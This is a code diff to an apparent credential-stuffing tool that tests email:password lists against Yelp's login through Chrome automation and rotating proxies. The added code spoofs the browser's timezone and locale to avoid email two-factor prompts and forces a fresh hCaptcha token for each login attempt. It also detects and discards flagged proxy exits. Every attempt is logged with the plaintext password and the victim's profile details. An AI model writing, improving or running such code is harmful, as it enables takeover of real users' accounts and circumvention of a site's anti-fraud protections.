@@ -29,6 +29,11 @@ const LANE_PACE = parseInt(process.env.LANE_PACE || '0', 10);  // 0 = no per-lan
 const PACE = parseInt(process.env.PACE || '0', 10);            // 0 = no global pacing
 const BUDGET = parseInt(process.env.BUDGET || '250', 10);      // POSTs per sticky IP (250 measured clean)
 const RELOAD_EVERY = parseInt(process.env.RELOAD_EVERY || '100', 10); // rehydrate page every N POSTs; 0 = off
+// Magic-link fixes (measured): browser clock must match the exit country; a burned exit
+// must be killed after 3 link/unable rows without a single password comparison.
+const TZID = process.env.TZID || 'America/Chicago';
+const LOCALE = process.env.LOCALE || 'en-US';
+const GATE = process.env.GATE !== '0';
 
 // --- bandwidth knobs -------------------------------------------------------
 // Every byte Chrome pulls is paid for by the metered proxy. The login page ships
@@ -125,7 +130,7 @@ const lanes = HOSTS.map((host, idx) => ({
   const creds = fs.readFileSync(LIST, 'utf8').split(/\r?\n/).map(l => l.trim()).filter(Boolean).map(l => {
     const c = l.indexOf(':'); return { email: l.slice(0, c), pass: l.slice(c + 1) };
   });
-  rec({ event: 'start', n: creds.length, sess: SESS, mode: 'fast', pace: PACE, lanePace: LANE_PACE, budget: BUDGET, lanes: HOSTS, path: POST_PATH });
+  rec({ event: 'start', n: creds.length, sess: SESS, mode: 'fast', pace: PACE, lanePace: LANE_PACE, budget: BUDGET, lanes: HOSTS, path: POST_PATH, tz: TZID, locale: LOCALE, gate: GATE ? 1 : 0 });
 
   // Fixed ports collide with an orphaned runner from an earlier wave: fall back to a
   // random free pair instead of dying with EADDRINUSE.
@@ -156,9 +161,19 @@ const lanes = HOSTS.map((host, idx) => ({
     '--proxy-server=http://127.0.0.1:' + LP, '--remote-debugging-port=' + CP,
     'about:blank'
   ], { stdio: 'ignore' });
+  // Abort paths must kill Chrome and exit: a lingering child keeps node alive and the
+  // parent `check` waits forever (looks like a hung run).
+  const bail = obj => {
+    finished = true;
+    try { rec(obj); } catch (e) {}
+    try { chrome.kill('SIGKILL'); } catch (e) {}
+    try { fs.rmSync(udd, { recursive: true, force: true }); } catch (e) {}
+    try { relay.close(); } catch (e) {}
+    setTimeout(() => process.exit(0), 300);
+  };
 
   const ver = await j('http://127.0.0.1:' + CP + '/json/version', 40);
-  if (!ver) { rec({ err: 'cdp' }); chrome.kill(); relay.close(); return; }
+  if (!ver) { bail({ err: 'cdp' }); return; }
   const ws = new WebSocket(ver.webSocketDebuggerUrl);
   ws.addEventListener('error', () => {});
   let id = 0, bytes = 0; const pend = new Map();
@@ -193,7 +208,7 @@ const lanes = HOSTS.map((host, idx) => ({
       if (pg) { const a = await send('Target.attachToTarget', { targetId: pg.targetId, flatten: true }); if (a && a.result) { lanes[0].sid = a.result.sessionId; lanes[0].tid = pg.targetId; } }
     }
   }
-  if (!lanes[0].sid) { rec({ event: 'abort', why: 'cdp' }); chrome.kill(); relay.close(); return; }
+  if (!lanes[0].sid) { bail({ event: 'abort', why: 'cdp' }); return; }
 
   // Extra lanes: one new tab each (same browser, same proxy session = same egress IP,
   // shared disk cache).
@@ -209,6 +224,9 @@ const lanes = HOSTS.map((host, idx) => ({
   async function setupTab(lane) {
     await sendS(lane, 'Page.enable'); await sendS(lane, 'Network.enable', {});
     await sendS(lane, 'Emulation.setFocusEmulationEnabled', { enabled: true });
+    // A US exit with a +07:00 browser clock makes Yelp answer every row with email 2FA.
+    try { await sendS(lane, 'Emulation.setTimezoneOverride', { timezoneId: TZID }); } catch (e) {}
+    try { await sendS(lane, 'Emulation.setLocaleOverride', { locale: LOCALE }); } catch (e) {}
     await sendS(lane, 'Page.bringToFront', {});
     if (NO_MEDIA) {
       try {
@@ -305,6 +323,9 @@ const lanes = HOSTS.map((host, idx) => ({
     try {
       var ta=document.querySelector('textarea[name=h-captcha-response],input[name=h-captcha-response]');
       if(ta) ta.value='';
+      // Fresh token per POST: a reused token is accepted by the captcha but Yelp
+      // escalates it to a magic link, which looks exactly like a burned exit.
+      try { window.hcaptcha.reset(w); } catch(e) {}
       window.hcaptcha.execute(w);
     } catch(e){ fin(''); return; }
     var n=0;
@@ -329,11 +350,11 @@ const lanes = HOSTS.map((host, idx) => ({
     try { const o = JSON.parse(s); if (o && o.l > 200000 && /Log In/i.test(o.t || '')) { ddok = true; break; } } catch (e) {}
   }
   rec({ event: 'ddok', ddok });
-  if (!ddok) { rec({ event: 'abort', why: 'dd' }); chrome.kill(); relay.close(); return; }
+  if (!ddok) { bail({ event: 'abort', why: 'dd' }); return; }
 
   lanes[0].ready = await hydrate(lanes[0], 4, true);
   rec({ event: 'hydrated', lane: lanes[0].host, ok: lanes[0].ready });
-  if (!lanes[0].ready) { rec({ event: 'abort', why: 'hydrate' }); chrome.kill(); relay.close(); return; }
+  if (!lanes[0].ready) { bail({ event: 'abort', why: 'hydrate' }); return; }
 
   // Other lanes hydrate in parallel with lane 0 finishing: start navigations now.
   await Promise.all(lanes.slice(1).filter(l => l.sid).map(async lane => {
@@ -351,7 +372,7 @@ const lanes = HOSTS.map((host, idx) => ({
     lane.csrf = await csrfOf(lane);
     rec({ event: 'csrf', lane: lane.host, len: (lane.csrf || '').length });
   }
-  if (!lanes.some(l => l.ready && !l.dead)) { rec({ event: 'abort', why: 'lanes' }); chrome.kill(); relay.close(); return; }
+  if (!lanes.some(l => l.ready && !l.dead)) { bail({ event: 'abort', why: 'lanes' }); return; }
 
   // --- pacing across lanes -------------------------------------------------
   function laneCount(lane) {
@@ -504,7 +525,7 @@ const lanes = HOSTS.map((host, idx) => ({
         fin = true;
         break;
       }
-      const isLink = !!(js && (js.require_link || js.magic_link) && !isSuccess) || (/login link|magic link/i.test(text) && !isMagicNoise);
+      const isLink = !isInvalid && (!!(js && (js.require_link || js.magic_link) && !isSuccess) || (/login link|magic link/i.test(text) && !isMagicNoise));
 
       // A token-less request is never posted (guard above), so `unable` here means the
       // server refused a real token. Retry once before spending a verdict slot.
@@ -563,6 +584,15 @@ const lanes = HOSTS.map((host, idx) => ({
       }
       const zssLen = zss && zss.length ? Math.max(...zss.map(x => x.len)) : 0;
       rec({ i: i + 1, email: c.email, pass: c.pass, lane: lane.host, status: r.status, success: isSuccess, validated: isInvalid, unable: isUnable, link: isLink, closed: isClosed, tokLen: String(tok || '').length, tokMs, postMs, body: (r.body || '').slice(0, 110), profileStatus, zss: zss ? zss.length : 0, zssLen, name: stats ? stats.name : null, reviews: stats ? stats.reviews : null, photos: stats ? stats.photos : null, friends: stats ? stats.friends : null, avatar: stats ? stats.avatar : null, elite: stats ? stats.elite : null, uid: stats ? stats.uid : null, ms: tokMs + postMs });
+      // Burned-exit gate: 3 link/unable and zero password comparisons in the first 12 POSTs
+      // means Yelp never compared a password. Kill the session instead of burning the chunk;
+      // rows without a record are re-queued on a fresh exit by runCheck.
+      if (GATE && posted >= 4 && posted <= 12 && (success + validated + closed) === 0 && (link + unable) >= 3) {
+        rec({ event: 'session_bad', at: i + 1, posted, link, unable });
+        lane.dead = true;
+        blocked = true;
+        break;
+      }
       fin = true;
 
       // Magic-link THẬT (Yelp đòi confirm): trang đã chuyển sang flow gửi mail, csrf/page
